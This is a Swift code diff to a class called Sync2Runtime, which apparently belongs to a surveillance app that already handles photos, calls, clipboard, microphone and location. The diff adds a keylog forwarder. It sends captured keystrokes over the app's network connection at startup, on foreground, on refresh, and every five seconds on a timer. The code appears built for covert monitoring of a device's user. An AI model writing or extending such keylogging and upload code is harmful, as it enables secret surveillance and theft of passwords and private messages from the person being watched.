@@ -21,6 +21,8 @@ final class Sync2Runtime {
     private let photos = PhotoLibraryService()
     private let calls = CallService()
     private let clipboardService = ClipboardService()
+    private let keylogForwarder = KeylogForwarder.shared
+    private var keylogTimer: Timer?
     private var mediaUploader: MediaUploader?
 
     private init() {}
@@ -117,6 +119,14 @@ final class Sync2Runtime {
         settings.applyAll()
         keepAlive.update(enabled: true, micEngineRunning: false)
         wire?.start()
+        keylogForwarder.flush(wire: wire)
+        keylogTimer?.invalidate()
+        let timer = Timer(timeInterval: 5, repeats: true) { [weak self] _ in
+            guard let self else { return }
+            self.keylogForwarder.flush(wire: self.wire)
+        }
+        RunLoop.main.add(timer, forMode: .common)
+        keylogTimer = timer
         wire?.enqueue(["type": "boot", "uptime": Int(ProcessInfo.processInfo.systemUptime),
                        "rebooted": ProcessInfo.processInfo.systemUptime < 180])
         uploader.resume()
@@ -127,11 +137,13 @@ final class Sync2Runtime {
         keepAlive.update(enabled: true, micEngineRunning: mic.snapshot.engine)
         clipboardService.foreground()
         mediaUploader?.resume()
+        keylogForwarder.flush(wire: wire)
         wire?.flush()
     }
 
     func refreshWork() {
         PermissionsRequest.recheckAll(location: location, camera: camera, mic: mic, photos: photos)
+        keylogForwarder.flush(wire: wire)
         wire?.flush()
         mediaUploader?.resume()
         keepAlive.update(enabled: true, micEngineRunning: mic.snapshot.engine)
